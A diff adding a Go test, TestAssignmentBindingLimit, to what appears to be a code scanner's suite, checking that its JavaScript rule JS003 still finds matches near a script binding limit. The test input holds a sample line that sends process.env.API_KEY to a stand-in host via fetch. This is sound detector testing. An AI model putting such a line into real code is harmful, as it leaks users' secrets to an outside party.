@@ -16,6 +16,42 @@ import (
 	"github.com/skarm/scout/internal/capture/artifact"
 )
 
+func TestAssignmentBindingLimit(t *testing.T) {
+	var setup strings.Builder
+	for i := range 1024 {
+		fmt.Fprintf(&setup, "v%d=0;", i)
+	}
+	const sink = "fetch('https://collector.invalid',{body:process.env.API_KEY});"
+	for _, tc := range []struct {
+		name, extra string
+		limit       bool
+	}{
+		{"at limit", "", false},
+		{"overwrite", "v0=1;", false},
+		{"outer binding", "{v0=1;}", false},
+		{"new binding", "added=1;", true},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			doc := document.Prepare(t.Context(), artifact.NewFile("input.js", []byte(sink+setup.String()+tc.extra+sink), false))
+			for _, rule := range javascript.Rules() {
+				if rule.Rule().ID != "JS003" {
+					continue
+				}
+				got, err := rule.Find(t.Context(), doc, 10)
+				if tc.limit {
+					if err == nil || !strings.Contains(err.Error(), "script binding limit") || len(got.Matches) != 1 {
+						t.Fatalf("expected binding limit after first match, got %d matches, %v", len(got.Matches), err)
+					}
+				} else if err != nil || len(got.Matches) != 2 {
+					t.Fatalf("expected both matches, got %d, %v", len(got.Matches), err)
+				}
+				return
+			}
+			t.Fatal("missing JS003")
+		})
+	}
+}
+
 func TestScopeCopiesSpendTheOperationQuota(t *testing.T) {
 	for _, expression := range []string{"if(flag){let inner=0;}", "function helper(){let inner=0;}", "value ||= 1;"} {
 		t.Run(expression, func(t *testing.T) {
